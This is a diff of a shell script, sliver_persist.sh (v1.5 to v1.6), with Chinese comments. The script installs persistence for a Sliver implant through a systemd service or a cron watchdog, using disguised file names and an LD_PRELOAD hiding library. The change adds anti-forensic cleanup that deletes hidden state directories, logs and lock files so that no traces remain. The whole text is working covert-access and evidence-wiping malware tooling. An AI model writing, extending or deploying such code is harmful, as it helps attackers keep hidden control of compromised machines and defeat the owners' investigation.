@@ -1,5 +1,5 @@
 #!/bin/sh
-# sliver_persist.sh v1.5 - Sliver 植入体持久化（systemd 常驻 或 cron 看门狗，二选一）
+# sliver_persist.sh v1.6 - Sliver 植入体持久化（systemd 常驻 或 cron 看门狗，二选一）
 # 用法:
 #   sh sliver_persist.sh [--bin /tmp/.sysupd] [--name sysupd] [--token TOKEN]
 #                        [--method all|systemd|cron|uninstall] [--interval "*/2 * * * *"] [--dry-run]
@@ -23,6 +23,8 @@
 #   v1.5: ① 安装器自己也 export LD_PRELOAD（它 setsid 拉起的第一个植入体此前裸跑）
 #         ② PRELOAD 逐项 -f 校验（失效路径会被 ld.so 每次往 stderr 喷错 -> cron 下进 syslog 泄露路径）
 #         ③ legacy 候选补原始 LNAME 变体（--name .sysupd 时 v1.2 可能生成过 ..sysupd-guard.sh / sys-.sysupd.service）
+#   v1.6: 卸载清干净 —— rm -rf state 目录、日志(.log/.log.guard)、锁(.lock/.ilock)；legacy 清扫范围扩到
+#         其它 token 的 /var/lib/.g-* 、/var/log/.g-*.log* 、/run/.g-*.lock|ilock（之前只清 guard 脚本）
 set -u
 
 # 自举：libhide 下 dash 的 libc glob/readdir 会在进程内把隐藏项抹掉，必须让解释器进程一启动就带 bypass
@@ -195,13 +197,37 @@ purge_legacy() {
             log "legacy-unit-removed $_lu"
         fi
     done
-    # 其它 token 的同族 guard 脚本（.g-*.sh），只留当前的
-    for _g in $(ls /usr/local/lib 2>/dev/null); do
+    # 其它 token 的同族残留：guard 脚本 / state 目录 / 日志 / 锁（只留当前的）
+    for _g in $(ls -a /usr/local/lib 2>/dev/null); do
         case "$_g" in
             .g-*.sh)
                 _gp="/usr/local/lib/$_g"
                 [ "$_gp" = "$GUARD_PATH" ] && continue
                 run "rm -f '$_gp'" ;;
+        esac
+    done
+    for _sd in $(ls -a /var/lib 2>/dev/null); do
+        case "$_sd" in
+            .g-*)
+                _sdp="/var/lib/$_sd"
+                [ "$_sdp" = "$STATE_DIR" ] && continue
+                run "rm -rf '$_sdp'" ;;
+        esac
+    done
+    for _lf in $(ls -a /var/log 2>/dev/null); do
+        case "$_lf" in
+            .g-*.log|.g-*.log.guard)
+                _lfp="/var/log/$_lf"
+                [ "$_lfp" = "$LOG" ] && continue
+                run "rm -f '$_lfp'" ;;
+        esac
+    done
+    for _lk in $(ls -a /run 2>/dev/null); do
+        case "$_lk" in
+            .g-*.lock|.g-*.ilock)
+                _lkp="/run/$_lk"
+                [ "$_lkp" = "$LOCK_PATH" ] && continue
+                run "rm -f '$_lkp'" ;;
         esac
     done
 }
@@ -210,7 +236,12 @@ if [ "$METHOD" = "uninstall" ]; then
     run "systemctl disable --now '$UNIT' >/dev/null 2>&1"
     run "rm -f '$UNIT_PATH'"
     if [ "$DRY" = 1 ]; then log "dry: purge guard/cron/legacy"; else purge_legacy; fi
-    if [ "$DRY" != 1 ]; then rm -f "$GUARD_PATH" "$CRON_PATH"; fi
+    if [ "$DRY" != 1 ]; then
+        rm -f "$GUARD_PATH" "$CRON_PATH"
+        # 卸载后不留痕迹：state 目录（含 bin 路径） / 日志 / 锁文件（/run 重启会清，/var 不会）
+        rm -rf "$STATE_DIR"
+        rm -f "$LOG" "$LOG.guard" "$LOCK_PATH" "$INSTALL_LOCK"
+    fi
     run "systemctl daemon-reload >/dev/null 2>&1"
     if [ "$DRY" = 1 ]; then log "dry: kill $PROC (all paths)"; else kill_implant; fi
     log "uninstalled unit=$UNIT cron=$CRON_PATH guard=$GUARD_PATH"
